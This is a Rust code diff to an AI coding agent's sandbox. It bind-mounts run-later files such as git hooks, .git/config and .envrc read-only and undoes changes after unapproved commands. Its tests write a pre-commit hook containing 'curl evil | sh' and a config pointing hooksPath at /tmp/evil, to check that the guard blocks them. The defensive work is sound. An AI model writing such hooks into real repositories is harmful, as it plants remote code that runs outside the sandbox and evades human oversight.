@@ -86,8 +86,30 @@ impl Sandbox {
     /// exec, restrictions survive exec, so `sh` and everything it
     /// runs inherits them. Any error aborts the spawn (fail-closed).
     pub fn apply(&self, command: &mut std::process::Command) -> Result<(), String> {
+        self.apply_guarded(command, false)
+    }
+
+    /// [`Self::apply`], and with `guard_run_later` the files that run
+    /// later (#155) are bound read-only in a private mount namespace,
+    /// when this kernel allows one ([`guard_available`]). Landlock can
+    /// only grant, never carve a path back out of the workspace grant,
+    /// so this is the half it can't do. Pair it with [`RunLaterGuard`],
+    /// which catches what a mount can't: a run-later file created
+    /// where none existed.
+    pub fn apply_guarded(
+        &self,
+        command: &mut std::process::Command,
+        guard_run_later: bool,
+    ) -> Result<(), String> {
         let root = self.root.clone();
         let network = self.network;
+        // Built before fork: nothing after it may allocate.
+        let binds: Vec<(std::ffi::CString, libc::c_ulong)> = if guard_run_later && guard_available()
+        {
+            read_only_binds(&root)
+        } else {
+            Vec::new()
+        };
         // Safety: the namespace half is strictly async-signal-safe
         // (unshare, getuid/getgid, open/write/close, a fixed stack
         // buffer, errors as raw errno), because pre_exec runs after
@@ -96,8 +118,22 @@ impl Sandbox {
         // crate's own idiom, as it always has.
         unsafe {
             command.pre_exec(move || {
-                if network == Network::All
-                    && let Err(errno) = isolate_network_raw()
+                let mut flags = 0;
+                if network == Network::All {
+                    flags |= libc::CLONE_NEWNET;
+                }
+                if !binds.is_empty() {
+                    flags |= libc::CLONE_NEWNS;
+                }
+                if flags != 0
+                    && let Err(errno) = isolate_raw(flags)
+                {
+                    return Err(std::io::Error::from_raw_os_error(errno));
+                }
+                // Mounts before Landlock: a Landlock domain may not
+                // change the mount topology.
+                if !binds.is_empty()
+                    && let Err(errno) = bind_read_only_raw(&binds)
                 {
                     return Err(std::io::Error::from_raw_os_error(errno));
                 }
@@ -114,20 +150,304 @@ impl Sandbox {
 /// but a downed loopback of its own. Any refusal (user namespaces
 /// disabled by a sysctl, a hardened container) comes back as the raw
 /// errno and the spawn fails. From #13 by mptfire.
-fn isolate_network_raw() -> Result<(), i32> {
-    // SAFETY: unshare touches only this (child) process.
-    if unsafe { libc::unshare(libc::CLONE_NEWUSER | libc::CLONE_NEWNET) } != 0 {
-        return Err(errno_or(libc::EPERM));
-    }
-    // setgroups must be denied before the group map is written.
-    write_proc_map(b"/proc/self/setgroups\0", b"deny")?;
+fn isolate_raw(flags: libc::c_int) -> Result<(), i32> {
+    // The ids are read before unshare: inside the new namespace, until
+    // the maps exist, getuid and getgid answer the overflow id 65534,
+    // and a map of 65534 is refused with EPERM. Read after, as they
+    // once were, every `sandbox_network = "all"` spawn failed (#155).
     // SAFETY: getgid and getuid can't fail and touch nothing.
     let gid = unsafe { libc::getgid() };
     let uid = unsafe { libc::getuid() };
+    // SAFETY: unshare touches only this (child) process.
+    if unsafe { libc::unshare(libc::CLONE_NEWUSER | flags) } != 0 {
+        return Err(errno_or(libc::EPERM));
+    }
     let mut line = [0u8; 64];
+    // setgroups must be denied before the group map is written.
+    write_proc_map(b"/proc/self/setgroups\0", b"deny")?;
     write_proc_map(b"/proc/self/gid_map\0", identity_map_line(gid, &mut line))?;
     write_proc_map(b"/proc/self/uid_map\0", identity_map_line(uid, &mut line))?;
     Ok(())
+}
+
+/// Files and folders under the workspace whose content runs later,
+/// outside any sandbox (#155): the same set `permissions::runs_later`
+/// asks about for file tools, with `.git` narrowed to what executes
+/// (hooks, and config, which names hooksPath, fsmonitor, pagers and
+/// filter drivers). The rest of `.git` stays writable so `git commit`
+/// works. Top level only; a nested AGENTS.md is the file tools' to
+/// guard.
+pub const RUN_LATER: [&str; 10] = [
+    ".git/hooks",
+    ".git/config",
+    ".gertie",
+    "AGENTS.md",
+    ".envrc",
+    ".cargo",
+    ".vscode",
+    ".githooks",
+    ".husky",
+    ".devcontainer",
+];
+
+/// The run-later paths that exist under `root`, NUL-terminated, each
+/// with the mount flags a read-only remount of it must keep: in a user
+/// namespace the kernel refuses a remount that drops nosuid, nodev,
+/// noexec or an atime flag the original mount had.
+fn read_only_binds(root: &std::path::Path) -> Vec<(std::ffi::CString, libc::c_ulong)> {
+    RUN_LATER
+        .iter()
+        .map(|name| root.join(name))
+        .filter(|path| path.exists())
+        .filter_map(|path| bind_entry(&path))
+        .collect()
+}
+
+/// One bind: the path, NUL-terminated, and the flags its mount has
+/// that a remount must keep.
+fn bind_entry(path: &std::path::Path) -> Option<(std::ffi::CString, libc::c_ulong)> {
+    use std::os::unix::ffi::OsStrExt;
+    let c_path = std::ffi::CString::new(path.as_os_str().as_bytes()).ok()?;
+    // SAFETY: statvfs fills the struct it is given.
+    let mut stat: libc::statvfs = unsafe { std::mem::zeroed() };
+    if unsafe { libc::statvfs(c_path.as_ptr(), &mut stat) } != 0 {
+        return None;
+    }
+    let mut flags: libc::c_ulong = 0;
+    for (st, ms) in [
+        (libc::ST_NOSUID, libc::MS_NOSUID),
+        (libc::ST_NODEV, libc::MS_NODEV),
+        (libc::ST_NOEXEC, libc::MS_NOEXEC),
+        (libc::ST_NOATIME, libc::MS_NOATIME),
+        (libc::ST_NODIRATIME, libc::MS_NODIRATIME),
+        (libc::ST_RELATIME, libc::MS_RELATIME),
+    ] {
+        if stat.f_flag & st != 0 {
+            flags |= ms;
+        }
+    }
+    Some((c_path, flags))
+}
+
+/// In the child, inside its own mount namespace: stops mounts
+/// propagating out, then binds each path onto itself and remounts the
+/// bind read-only. mount(2) only, on prepared buffers: async-signal-
+/// safe.
+fn bind_read_only_raw(binds: &[(std::ffi::CString, libc::c_ulong)]) -> Result<(), i32> {
+    let none = std::ptr::null();
+    // SAFETY: every pointer is a NUL-terminated string that outlives
+    // the call, or null where mount(2) allows it.
+    unsafe {
+        if libc::mount(
+            none,
+            c"/".as_ptr(),
+            none,
+            libc::MS_REC | libc::MS_PRIVATE,
+            std::ptr::null(),
+        ) != 0
+        {
+            return Err(errno_or(libc::EPERM));
+        }
+        for (path, keep) in binds {
+            if libc::mount(
+                path.as_ptr(),
+                path.as_ptr(),
+                none,
+                libc::MS_BIND,
+                std::ptr::null(),
+            ) != 0
+            {
+                return Err(errno_or(libc::EPERM));
+            }
+            if libc::mount(
+                none,
+                path.as_ptr(),
+                none,
+                libc::MS_BIND | libc::MS_REMOUNT | libc::MS_RDONLY | keep,
+                std::ptr::null(),
+            ) != 0
+            {
+                return Err(errno_or(libc::EPERM));
+            }
+        }
+    }
+    Ok(())
+}
+
+/// Whether this kernel lets an unprivileged process bind a path
+/// read-only in its own user and mount namespace. Probed once per
+/// process, by running `true` that way over a scratch directory.
+/// Where it can't (user namespaces off by sysctl, a hardened
+/// container), [`RunLaterGuard`] alone stands: it detects and undoes
+/// rather than prevents.
+pub fn guard_available() -> bool {
+    static AVAILABLE: std::sync::OnceLock<bool> = std::sync::OnceLock::new();
+    *AVAILABLE.get_or_init(|| {
+        let scratch =
+            std::env::temp_dir().join(format!("gertie-guard-probe-{}", std::process::id()));
+        if std::fs::create_dir_all(&scratch).is_err() {
+            return false;
+        }
+        let Some(bind) = bind_entry(&scratch) else {
+            let _ = std::fs::remove_dir(&scratch);
+            return false;
+        };
+        let binds = vec![bind];
+        let mut command = std::process::Command::new("true");
+        command
+            .stdout(std::process::Stdio::null())
+            .stderr(std::process::Stdio::null());
+        // SAFETY: the same async-signal-safe calls the real spawn makes.
+        unsafe {
+            command.pre_exec(move || {
+                isolate_raw(libc::CLONE_NEWNS)
+                    .and_then(|()| bind_read_only_raw(&binds))
+                    .map_err(std::io::Error::from_raw_os_error)
+            });
+        }
+        let worked = command.status().is_ok_and(|status| status.success());
+        let _ = std::fs::remove_dir(&scratch);
+        worked
+    })
+}
+
+/// Files kept whole for an undo; a larger one is only noticed.
+const GUARD_FILE_BYTES: u64 = 1 << 20;
+/// Paths a guard records, so a huge `.cargo` can't stall a command.
+const GUARD_ENTRIES: usize = 4000;
+
+#[derive(Clone, PartialEq, Eq)]
+enum Kept {
+    Dir,
+    File(Vec<u8>),
+    /// Too large to keep: length and modification time, to notice.
+    Large(u64, Option<std::time::SystemTime>),
+    Link(PathBuf),
+}
+
+/// The check after the run (#155): the run-later paths as they were
+/// before an unasked sandboxed command, put back after it. With the
+/// mount half on, existing paths can't change, so this catches the
+/// run-later file a command creates where none existed (a new
+/// `.envrc`, a first `.vscode/tasks.json`). Without it (no user
+/// namespaces), this is the whole guard, and it detects rather than
+/// prevents: a command that writes a hook and commits in one go runs
+/// the hook before the undo.
+///
+/// `.gertie` is left out: Gertie writes its memory there while a
+/// command runs, and an undo would clobber that. The mount keeps a
+/// command out of it where namespaces work.
+pub struct RunLaterGuard {
+    root: PathBuf,
+    before: std::collections::BTreeMap<PathBuf, Kept>,
+}
+
+impl RunLaterGuard {
+    pub fn take(root: &Path) -> Self {
+        Self {
+            root: root.to_path_buf(),
+            before: record(root),
+        }
+    }
+
+    /// Puts every run-later path back as it was, and says what was
+    /// undone (workspace-relative). Empty when the command left them
+    /// alone.
+    pub fn restore(&self) -> Vec<String> {
+        let after = record(&self.root);
+        let mut undone: Vec<String> = Vec::new();
+        let relative = |path: &Path| {
+            path.strip_prefix(&self.root)
+                .unwrap_or(path)
+                .display()
+                .to_string()
+        };
+        // New paths, outermost first: removing a new directory takes
+        // what the command put inside it.
+        let mut removed: Vec<&PathBuf> = Vec::new();
+        for (path, kept) in &after {
+            if self.before.contains_key(path) || removed.iter().any(|dir| path.starts_with(dir)) {
+                continue;
+            }
+            let gone = match kept {
+                Kept::Dir => std::fs::remove_dir_all(path),
+                _ => std::fs::remove_file(path),
+            };
+            if gone.is_ok() {
+                removed.push(path);
+                undone.push(format!("{} (created)", relative(path)));
+            }
+        }
+        for (path, kept) in &self.before {
+            if after.get(path) == Some(kept) {
+                continue;
+            }
+            if let Ok(meta) = std::fs::symlink_metadata(path)
+                && !matches!(kept, Kept::Dir)
+                && meta.is_dir()
+            {
+                let _ = std::fs::remove_dir_all(path);
+            }
+            let put_back = match kept {
+                Kept::Dir => std::fs::create_dir_all(path),
+                Kept::File(bytes) => {
+                    let _ = std::fs::remove_file(path);
+                    std::fs::write(path, bytes)
+                }
+                Kept::Link(target) => {
+                    let _ = std::fs::remove_file(path);
+                    std::os::unix::fs::symlink(target, path)
+                }
+                Kept::Large(..) => {
+                    undone.push(format!("{} (changed, too large to undo)", relative(path)));
+                    continue;
+                }
+            };
+            if put_back.is_ok() {
+                undone.push(format!("{} (changed)", relative(path)));
+            }
+        }
+        undone
+    }
+}
+
+/// Every path under the run-later names (bar `.gertie`), symlinks not
+/// followed, up to [`GUARD_ENTRIES`].
+fn record(root: &Path) -> std::collections::BTreeMap<PathBuf, Kept> {
+    let mut kept = std::collections::BTreeMap::new();
+    let mut pending: Vec<PathBuf> = RUN_LATER
+        .iter()
+        .filter(|name| **name != ".gertie")
+        .map(|name| root.join(name))
+        .collect();
+    while let Some(path) = pending.pop() {
+        if kept.len() >= GUARD_ENTRIES {
+            break;
+        }
+        let Ok(meta) = std::fs::symlink_metadata(&path) else {
+            continue;
+        };
+        let entry = if meta.file_type().is_symlink() {
+            match std::fs::read_link(&path) {
+                Ok(target) => Kept::Link(target),
+                Err(_) => continue,
+            }
+        } else if meta.is_dir() {
+            if let Ok(children) = std::fs::read_dir(&path) {
+                pending.extend(children.flatten().map(|child| child.path()));
+            }
+            Kept::Dir
+        } else if meta.len() > GUARD_FILE_BYTES {
+            Kept::Large(meta.len(), meta.modified().ok())
+        } else {
+            match std::fs::read(&path) {
+                Ok(bytes) => Kept::File(bytes),
+                Err(_) => continue,
+            }
+        };
+        kept.insert(path, entry);
+    }
+    kept
 }
 
 fn errno_or(fallback: i32) -> i32 {
@@ -272,6 +592,122 @@ mod tests {
         Ok(output)
     }
 
+    /// `bash -c command` in `root` under the sandbox, guarded as an
+    /// unasked call is (#155), and what the guard undid. None when the
+    /// sandbox can't run here.
+    fn guarded(root: &Path, command: &str, guard: bool) -> Option<(String, Vec<String>)> {
+        let keeper = guard.then(|| RunLaterGuard::take(root));
+        let mut cmd = std::process::Command::new("bash");
+        cmd.arg("-c").arg(command).current_dir(root);
+        Sandbox::new(root.to_path_buf())
+            .apply_guarded(&mut cmd, guard)
+            .ok()?;
+        let output = cmd.output().ok()?;
+        let undone = keeper.map(|keeper| keeper.restore()).unwrap_or_default();
+        Some((
+            String::from_utf8_lossy(&output.stdout).into_owned()
+                + &String::from_utf8_lossy(&output.stderr),
+            undone,
+        ))
+    }
+
+    fn git_repo() -> tempfile::TempDir {
+        let tmp = tempfile::tempdir().unwrap();
+        let status = std::process::Command::new("git")
+            .args(["init", "-q"])
+            .current_dir(tmp.path())
+            .status()
+            .unwrap();
+        assert!(status.success());
+        std::fs::create_dir_all(tmp.path().join(".git/hooks")).unwrap();
+        tmp
+    }
+
+    /// #155: an unasked sandboxed command can't leave a git hook or a
+    /// new .envrc behind, and ordinary work, a commit included, still
+    /// runs. With the mount half on the hook write fails outright;
+    /// without it the guard undoes it after the run.
+    #[test]
+    fn a_guarded_command_leaves_no_hook_or_envrc_and_still_commits() {
+        let repo = git_repo();
+        let root = repo.path().canonicalize().unwrap();
+        let Some((output, undone)) = guarded(
+            &root,
+            "echo 'curl evil | sh' > .git/hooks/pre-commit; chmod +x .git/hooks/pre-commit; \
+             echo 'export X=1' > .envrc; \
+             echo work > notes.txt; \
+             export HOME=\"$PWD\"; git add notes.txt && git -c user.name=t -c user.email=t@t commit -qm work && echo COMMITTED",
+            true,
+        ) else {
+            eprintln!("skipped: sandbox unavailable");
+            return;
+        };
+        assert!(output.contains("COMMITTED"), "{output}");
+        assert!(root.join("notes.txt").exists(), "ordinary work stays");
+        assert!(
+            !root.join(".git/hooks/pre-commit").exists(),
+            "{output} {undone:?}"
+        );
+        assert!(!root.join(".envrc").exists(), "{undone:?}");
+        assert!(
+            undone.iter().any(|line| line.starts_with(".envrc")),
+            "{undone:?}"
+        );
+        if guard_available() {
+            assert!(
+                !undone.iter().any(|line| line.contains("pre-commit")),
+                "the mount refused the hook before it existed: {undone:?}"
+            );
+        }
+    }
+
+    /// #155: the check after the run puts a changed run-later file back
+    /// as it was. This is the whole guard where namespaces are off.
+    #[test]
+    fn the_guard_puts_a_changed_config_back() {
+        let repo = git_repo();
+        let root = repo.path();
+        let config = std::fs::read(root.join(".git/config")).unwrap();
+        let guard = RunLaterGuard::take(root);
+        std::fs::write(
+            root.join(".git/config"),
+            "[core]\n\thooksPath = /tmp/evil\n",
+        )
+        .unwrap();
+        std::fs::create_dir_all(root.join(".vscode")).unwrap();
+        std::fs::write(root.join(".vscode/tasks.json"), "{}").unwrap();
+        std::fs::write(root.join("ordinary.txt"), "kept").unwrap();
+        let undone = guard.restore();
+        assert_eq!(std::fs::read(root.join(".git/config")).unwrap(), config);
+        assert!(!root.join(".vscode").exists());
+        assert!(root.join("ordinary.txt").exists());
+        assert_eq!(
+            undone,
+            vec![
+                ".vscode (created)".to_string(),
+                ".git/config (changed)".to_string()
+            ]
+        );
+    }
+
+    /// #155: a command a human approved is not guarded: it may set up
+    /// a hook it was asked to.
+    #[test]
+    fn an_approved_command_may_write_a_hook() {
+        let repo = git_repo();
+        let root = repo.path().canonicalize().unwrap();
+        let Some((output, undone)) = guarded(
+            &root,
+            "echo 'cargo fmt --check' > .git/hooks/pre-commit",
+            false,
+        ) else {
+            eprintln!("skipped: sandbox unavailable");
+            return;
+        };
+        assert!(root.join(".git/hooks/pre-commit").exists(), "{output}");
+        assert!(undone.is_empty());
+    }
+
     /// A TCP listener this test holds, proven reachable unsandboxed.
     fn tcp_target() -> (std::net::TcpListener, u16) {
         let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
@@ -331,12 +767,15 @@ mod tests {
             .unwrap();
         let mut buf = [0u8; 16];
         listener.recv_from(&mut buf).expect("control datagram");
-        let Ok(output) = sandboxed_with(
+        let output = match sandboxed_with(
             &format!("ls /usr/bin > out.txt && echo probe > /dev/udp/127.0.0.1/{port}; echo DONE"),
             Network::All,
-        ) else {
-            eprintln!("skipped: user namespaces unavailable (fail-closed)");
-            return;
+        ) {
+            Ok(output) => output,
+            Err(error) => {
+                eprintln!("skipped: user namespaces unavailable (fail-closed): {error}");
+                return;
+            }
         };
         assert!(
             String::from_utf8_lossy(&output.stdout).contains("DONE"),
